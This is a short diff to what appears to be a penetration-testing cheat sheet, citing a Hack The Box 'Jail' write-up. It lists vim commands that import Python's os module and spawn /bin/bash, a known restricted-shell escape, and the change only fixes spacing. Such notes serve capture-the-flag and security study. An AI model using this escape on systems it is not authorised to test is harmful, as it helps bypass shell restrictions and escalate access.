@@ -9,5 +9,5 @@
 * More from https://reboare.github.io/htb/htb-jail.html
 
 Or
-* `: py import os`
+* `:py import os`
 * `:py os.system("/bin/bash")`
